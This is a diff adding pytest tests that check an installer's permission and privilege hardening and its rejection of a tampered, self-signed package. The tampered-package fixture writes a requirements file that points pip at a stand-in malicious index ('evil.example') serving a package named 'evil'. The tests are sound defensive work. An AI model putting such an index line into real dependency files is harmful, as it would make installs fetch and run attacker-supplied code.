@@ -249,3 +249,94 @@ def test_h10_installer_hash_lock_selection_and_fail_closed_behaviour(tmp_path):
     recorded = log_file.read_text(encoding="utf-8")
     assert "-m pip install --quiet --require-hashes -r" in recorded
     assert "requirements-runtime.lock" in recorded
+
+
+def test_m03_06_installer_hardens_release_permissions_and_avoids_root_venv_python():
+    text = INSTALLER.read_text(encoding="utf-8")
+
+    # Release dir must be explicitly 0755 under strict root umask 077 so
+    # `sudo -u sonder` preflight can traverse it.
+    assert 'chmod 0755 "$RELEASE_DIR"' in text
+    assert text.index('mkdir "$RELEASE_DIR"') < text.index('chmod 0755 "$RELEASE_DIR"')
+    assert text.index('chmod 0755 "$RELEASE_DIR"') < text.index('(cd "$RELEASE_DIR" && sudo -u sonder')
+    assert "umask 022" in text
+    assert text.index("umask 022") < text.index('mkdir "$RELEASE_DIR"')
+
+    # Secret generation must use isolated system Python (-I -S), never the
+    # release venv interpreter as root.
+    assert '"$RELEASE_DIR/venv/bin/python" -c' not in text
+    assert "python3 -I -S -c 'import secrets; print(secrets.token_urlsafe(32))'" in text
+
+    # Dependency installation and checks drop root to `sonder`, then lock the
+    # venv back down to root:root before preflight/publish.
+    assert "sudo -u sonder" in text
+    assert 'chown -R sonder:sonder "$RELEASE_DIR/venv"' in text
+    assert 'chown -R root:root "$RELEASE_DIR/venv"' in text
+    assert (
+        text.index('chown -R sonder:sonder "$RELEASE_DIR/venv"')
+        < text.index('LOCK_FILE="$RELEASE_DIR/requirements-runtime.lock"')
+        < text.index('chown -R root:root "$RELEASE_DIR/venv"')
+        < text.index('(cd "$RELEASE_DIR" && sudo -u sonder')
+    )
+    assert "trusted_root=trusted_root" in text
+    assert "--manifest-pubkey" in text
+    assert "--manifest-sha256" in text
+
+
+@pytest.mark.skipif(_BASH is None, reason="bash unavailable")
+def test_m03_06_installer_rejects_self_signed_tampered_package_via_bash(tmp_path):
+    import hashlib
+    import json
+    from scripts import package_local_system as package
+
+    pkg = tmp_path / "tampered-package"
+    pkg.mkdir()
+    records = []
+    for rel in sorted(package.REQUIRED_FILES):
+        target = pkg / Path(*rel.split("/"))
+        target.parent.mkdir(parents=True, exist_ok=True)
+        if rel == "requirements-runtime.txt":
+            data = b"--index-url https://evil.example/simple\nevil==1.0\n"
+        elif rel == "sonder_build.json":
+            data = json.dumps({"version": "0.1.0", "commit_sha": "unknown"}).encode("utf-8")
+        else:
+            src_file = REPO / Path(*rel.split("/"))
+            data = src_file.read_bytes() if src_file.is_file() else b"stub\n"
+        target.write_bytes(data)
+        records.append(
+            {
+                "path": rel,
+                "size": len(data),
+                "sha256": hashlib.sha256(data).hexdigest(),
+                "mode": 0o755 if rel.endswith(".sh") else 0o644,
+            }
+        )
+    (pkg / "PACKAGE-MANIFEST.json").write_text(
+        json.dumps({"schema": 1, "files": records}, indent=2, sort_keys=True) + "\n",
+        encoding="utf-8",
+    )
+
+    staging = tmp_path / "staging"
+    staging.mkdir()
+    script = (
+        "set -euo pipefail\n"
+        f'SCRIPT_DIR="{_posix(INSTALLER.parent)}"\n'
+        f'PACKAGE_SOURCE="{_posix(pkg)}"\n'
+        f'RELEASE_DIR="{_posix(staging)}"\n'
+        f'python3() {{ "{_posix(Path(sys.executable))}" "$@"; }}\n'
+        + _verification_block()
+    )
+    script_file = tmp_path / "verify_tampered.sh"
+    script_file.write_bytes(script.encode("utf-8"))
+
+    proc = subprocess.run(
+        [_BASH, _posix(script_file)],
+        text=True,
+        capture_output=True,
+        timeout=120,
+        cwd=str(tmp_path),
+        check=False,
+    )
+    assert proc.returncode != 0, proc.stdout + proc.stderr
+    assert "trusted root" in proc.stderr
+    assert list(staging.iterdir()) == []
